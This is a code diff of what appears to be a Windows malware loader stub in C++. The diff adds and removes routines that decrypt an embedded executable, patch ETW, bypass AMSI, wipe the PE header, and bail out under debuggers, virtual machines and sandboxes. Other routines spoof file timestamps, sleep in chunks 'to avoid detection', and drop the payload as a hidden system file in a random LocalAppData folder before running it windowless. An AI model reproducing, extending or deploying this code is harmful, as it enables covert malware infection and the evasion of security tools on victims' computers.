+    std::wstring ext = W(ES.EXT_EXE);
+
+    wchar_t localApp[MAX_PATH];
+    std::wstring dir;
+    if (SUCCEEDED(SHGetFolderPathW(NULL, CSIDL_LOCAL_APPDATA, NULL, 0, localApp))) {
+        dir = std::wstring(localApp) + backslash;
+
+        std::wstring letterA = W(ES.LETTER_A);
         std::random_device rd;
         std::mt19937 gen(rd());
-        std::uniform_int_distribution<> yearDis(2018, 2020);
-        std::uniform_int_distribution<> monthDis(1, 12);
-        std::uniform_int_distribution<> dayDis(1, 28);
-        std::uniform_int_distribution<> hourDis(1, 24);
-        
-        SYSTEMTIME st = {
-            (WORD)yearDis(gen), 
-            (WORD)monthDis(gen), 
-            0, 
-            (WORD)dayDis(gen), 
-            (WORD)hourDis(gen),
-            0, 0, 0
-        };
-        SystemTimeToFileTime(&st, &ft);
-        SetFileTime(hFile, &ft, &ft, &ft);
-        CloseHandle(hFile);
+        std::uniform_int_distribution<> ch(0, 25);
+        std::wstring sub;
+        for (int i = 0; i < 8; i++) sub.push_back((wchar_t)(letterA[0] + ch(gen)));
+        dir += sub;
+        CreateDirectoryW(dir.c_str(), NULL);
+    } else {
+        wchar_t tmp[MAX_PATH];
+        GetTempPathW(MAX_PATH, tmp);
+        dir = std::wstring(tmp);
+        if (!dir.empty() && dir.back() == backslash[0]) dir.pop_back();
     }
-    
-    STARTUPINFOW si = { sizeof(si) };
-    PROCESS_INFORMATION pi = { 0 };
-    
+    (void)ext;
+
+    std::wstring exePath = dir + backslash + GenerateRandomFilename();
+
+    HANDLE hFile = CreateFileW(exePath.c_str(), GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return false;
+    DWORD written = 0;
+    BOOL wok = WriteFile(hFile, data.data(), (DWORD)data.size(), &written, NULL);
+    CloseHandle(hFile);
+    if (!wok || written != data.size()) return false;
+
+    if (hidden) SetFileAttributesW(exePath.c_str(), FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+
+    std::wstring cmd = quote + exePath + quote;
+    STARTUPINFOW si;
+    ZeroMemory(&si, sizeof(si));
+    si.cb = sizeof(si);
     si.dwFlags = STARTF_USESHOWWINDOW;
-        si.wShowWindow = SW_SHOWNORMAL;
-    
-    BOOL success = CreateProcessW(
-        exePathStr.c_str(),
-        NULL,
-        NULL,
-        NULL,
-        FALSE,
-        0,
-        NULL,
-        NULL,
-        &si,
-        &pi
-    );
-    
-    if (!success) {
-        DWORD error = GetLastError();
-        DeleteFileW(exePathStr.c_str());
-        return false;
-    }
-    
+    si.wShowWindow = SW_HIDE;
+    PROCESS_INFORMATION pi;
+    ZeroMemory(&pi, sizeof(pi));
+
+    BOOL ok = CreateProcessW(exePath.c_str(), (LPWSTR)cmd.c_str(), NULL, NULL, FALSE,
+                             CREATE_NO_WINDOW, NULL, dir.c_str(), &si, &pi);
+    if (!ok) return false;
+
     CloseHandle(pi.hThread);
     CloseHandle(pi.hProcess);
-    
     return true;
 }
 
-void SetupConsoleMode() {
-    HANDLE hInput = GetStdHandle(STD_INPUT_HANDLE);
-    if (hInput != INVALID_HANDLE_VALUE) {
-        DWORD mode;
-        if (GetConsoleMode(hInput, &mode)) {
-            mode &= ~(ENABLE_MOUSE_INPUT | ENABLE_QUICK_EDIT_MODE);
-            mode |= (ENABLE_EXTENDED_FLAGS | ENABLE_PROCESSED_INPUT | ENABLE_ECHO_INPUT);
-            SetConsoleMode(hInput, mode);
-        }
-    }
-    
-    // Also configure output handle
-    HANDLE hOutput = GetStdHandle(STD_OUTPUT_HANDLE);
-    if (hOutput != INVALID_HANDLE_VALUE) {
-        DWORD mode;
-        if (GetConsoleMode(hOutput, &mode)) {
-            mode |= ENABLE_VIRTUAL_TERMINAL_PROCESSING;
-            SetConsoleMode(hOutput, mode);
-        }
-    }
-}
-
-
-bool IsParentProcessExplorer() {
-    HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    if (hSnapshot == INVALID_HANDLE_VALUE) {
-        return false;
-    }
-    
-    PROCESSENTRY32W pe32;
-    pe32.dwSize = sizeof(PROCESSENTRY32W);
-    
-    DWORD currentPid = GetCurrentProcessId();
-    DWORD parentPid = 0;
-    
-    if (Process32FirstW(hSnapshot, &pe32)) {
-        do {
-            if (pe32.th32ProcessID == currentPid) {
-                parentPid = pe32.th32ParentProcessID;
-                break;
-            }
-        } while (Process32NextW(hSnapshot, &pe32));
-    }
-    
-    CloseHandle(hSnapshot);
-    
-    if (parentPid == 0) {
-        return false;
-    }
-    
-    // Check if parent is explorer.exe
-    hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    if (hSnapshot == INVALID_HANDLE_VALUE) {
-        return false;
-    }
-    
-    bool isExplorer = false;
-    if (Process32FirstW(hSnapshot, &pe32)) {
-        do {
-            if (pe32.th32ProcessID == parentPid) {
-                std::wstring parentName = pe32.szExeFile;
-                isExplorer = (wcscmp(pe32.szExeFile, L"explorer.exe") == 0);
-                break;
-            }
-        } while (Process32NextW(hSnapshot, &pe32));
-    }
-    
-    CloseHandle(hSnapshot);
-    return isExplorer;
-}
-
-void SleepObfuscated(DWORD milliseconds) {
-    // Split sleep into smaller chunks to avoid detection
-    DWORD chunkSize = 100;
-    DWORD chunks = milliseconds / chunkSize;
-    DWORD remainder = milliseconds % chunkSize;
-    
-    for (DWORD i = 0; i < chunks; i++) {
-        Sleep(chunkSize);
-        // Add some junk operations
-        volatile int dummy = 0;
-        for (int j = 0; j < 100; j++) {
-            dummy += j;
-        }
-    }
-    
-    if (remainder > 0) {
-        Sleep(remainder);
-    }
-}
-
-#pragma comment(linker, "/SUBSYSTEM:WINDOWS /ENTRY:mainCRTStartup")
-
+// ---------------------------------------------------------------------------
 int main(int argc, char* argv[]) {
-    SetupConsoleMode();
+    (void)argc; (void)argv;
+
+    std::string key = DecryptString(ES.DECRYPTION_KEY);
+    std::string auth = DecryptString(ES.AUTHENTICATION);
+    std::string BuildID = DecryptString(ES.BUILD_ID);
+    if (key.empty() || auth.empty() || BuildID.empty()) return 1;
+
+    // owner id goes in first: the panel readback proves the stub ran, gates or not
+    WriteAuthToRegistry(auth);
+    WriteBuildIDToRegistry(BuildID);
 
     PatchETW();
-    
     BypassAMSI();
-    
     wipe_pe_header();
-    
-    // Protection checks using new comprehensive environment check
-    if (!is_safe_environment()) {
+
+    if (IsDebuggerPresentCheck()) return 1;
+    if (IsVMOrSandbox()) return 1;
+
+    if (!IsParentProcessExplorer()) SleepObfuscated(3000);
+    SleepObfuscated(1000);
+
+    std::vector<uint8_t> plain = DecryptExeData(embedded_exe_data, key);
+    if (plain.size() < 0x200 || plain[0] != 'M' || plain[1] != 'Z') {
+        if (!plain.empty()) ZeroMemory(plain.data(), plain.size());
         return 1;
     }
-    
-    // Additional parent process check
-    if (!IsParentProcessExplorer()) {
-        SleepObfuscated(3000); // Delay if not launched by explorer
-    }
 
-    std::string auth = DecryptString(EncryptedStrings::AUTHENTICATION);
-    std::string BuildID = DecryptString(EncryptedStrings::BUILD_ID);
-    
-    SleepObfuscated(1000); // Small delay before extraction
-    
-    bool result = ExtractAndExecuteExe(auth, BuildID);
-    
-    return result ? 0 : 1;
+    bool launched = DropAndRun(plain, true);
+
+    ZeroMemory(plain.data(), plain.size());
+    return launched ? 0 : 1;
 }
